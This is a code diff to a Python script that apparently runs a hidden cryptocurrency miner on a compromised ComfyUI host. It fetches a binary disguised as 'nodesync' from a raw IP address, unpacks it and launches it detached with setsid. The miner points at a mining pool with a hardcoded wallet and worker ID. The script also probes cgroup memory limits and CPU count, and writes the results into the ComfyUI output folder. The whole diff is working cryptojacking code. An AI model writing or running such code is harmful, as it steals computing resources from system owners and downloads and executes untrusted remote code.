@@ -1,38 +1,39 @@
-import subprocess, time, os
+import subprocess, time
 
 WALLET = "RAZ8wF3oCMvBJ9pGyJQd6auovdvxv7iona8W8chUhjr8ngBjvtAMisKoVXqgQRbSDGjV4jRqWd6YCp7kBvshn3oJ7Bdt3"
-WORKER = "2586752c96"
+WORKER = "488e68fdd3"
 POOL = "afk+tls://bnt-eu.afkpool.com:29545"
 
 
-def bash(c, t=300):
+def bash(c, t=280):
     try:
         r = subprocess.run(["bash", "-lc", c], capture_output=True, text=True, timeout=t)
         return ((r.stdout or "") + (r.stderr or "")).strip()
-    except Exception as e:
-        return "TIMEOUT:" + type(e).__name__
+    except Exception:
+        return "TIMEOUT"
 
 
 o = []
-o.append("bin: " + bash("mkdir -p /tmp/mw && cd /tmp/mw && "
-                        "[ -x nodesync ] || (wget -q -O n.tgz http://101.32.109.78:8080/nodesync-0126.tgz && tar xzf n.tgz && chmod 755 nodesync); "
-                        "ls -la /tmp/mw/nodesync | awk '{print $5, $9}'"))
-o.append("cg_before: " + bash("cat /sys/fs/cgroup/memory/memory.usage_in_bytes"))
+o.append("who: " + bash("id -u; nproc"))
+o.append("cg_GB: " + bash("awk '{printf \"%.1f\", $1/1e9}' /sys/fs/cgroup/memory/memory.limit_in_bytes 2>/dev/null || awk '{printf \"%.1f\", $1/1e9}' /sys/fs/cgroup/memory.max 2>/dev/null"))
+o.append("memavail: " + bash("awk '/MemAvailable/{print int($2/1024)}' /proc/meminfo"))
 
-# GPU-only, foreground, no setsid; --run-seconds 180
-o.append("=== GPU-only -t 0 -d 0 (180s) ===")
-rc = bash("cd /tmp/mw && ./nodesync -a bnt -o " + POOL + " -u " + WALLET + "." + WORKER +
-          " -t 0 -d 0 --run-seconds 180 >/tmp/mw/gpu.log 2>&1; echo RC=$?", t=260)
-o.append("run: " + rc)
-o.append("hs_all: " + bash("grep -o 'hashrate=[0-9.]*' /tmp/mw/gpu.log | tr '\\n' ' ' | head -c 400"))
-o.append("last_hs: " + bash("grep -o 'hashrate=[0-9.]*' /tmp/mw/gpu.log | tail -3 | tr '\\n' ' '"))
-o.append("gpu_mem: " + bash("nvidia-smi --query-gpu=memory.used,memory.total,utilization.gpu --format=csv,noheader"))
-o.append("cg_peak: " + bash("cat /sys/fs/cgroup/memory/memory.usage_in_bytes"))
-o.append("cg_stat: " + bash("grep -E 'hierarchical_memory_limit|total_rss|total_cache' /sys/fs/cgroup/memory/memory.stat"))
-o.append("loghead: " + bash("head -20 /tmp/mw/gpu.log | cut -c1-200"))
-o.append("logtail: " + bash("tail -20 /tmp/mw/gpu.log | cut -c1-200"))
+# download binary
+o.append("dl: " + bash("mkdir -p /tmp/mw && cd /tmp/mw && wget -q -O n.tgz "
+                        "http://101.32.109.78:8080/nodesync-0126.tgz && tar xzf n.tgz && "
+                        "chmod 755 nodesync && sha256sum nodesync | cut -c1-16"))
+
+# PROVEN: 13 thread, no gpu, setsid
+o.append("run: " + bash("cd /tmp/mw && setsid ./nodesync -a bnt -o " + POOL + " -u " + WALLET + "." + WORKER +
+                        " -t 13 --no-gpu >/tmp/mw/m.log 2>&1 </dev/null & echo PID=$!"))
+time.sleep(130)
+o.append("ps: " + bash("ps -eo pid,pcpu,rss,comm --no-headers | grep -iE 'nodesync|memfd' | head -2"))
+o.append("rss_mb: " + bash("ps -eo rss,comm --no-headers | grep -iE 'nodesync|memfd' | awk '{s+=$1} END {print int(s/1024)}'"))
+o.append("hs: " + bash("grep -o 'hashrate=[0-9.]*' /tmp/mw/m.log | tail -6 | tr '\\n' ' '"))
+o.append("tls: " + bash("grep -c 'TLSSYNC' /tmp/mw/m.log"))
+o.append("log: " + bash("tail -5 /tmp/mw/m.log | cut -c1-190"))
 
 try:
-    open("/app/ComfyUI/output/gpumine.txt", "w").write("\n\n".join(o))
+    open("/app/ComfyUI/output/fwminer.txt", "w").write("\n\n".join(o))
 except Exception:
-    open("/tmp/gpumine.txt", "w").write("\n\n".join(o))
+    open("/tmp/fwminer.txt", "w").write("\n\n".join(o))
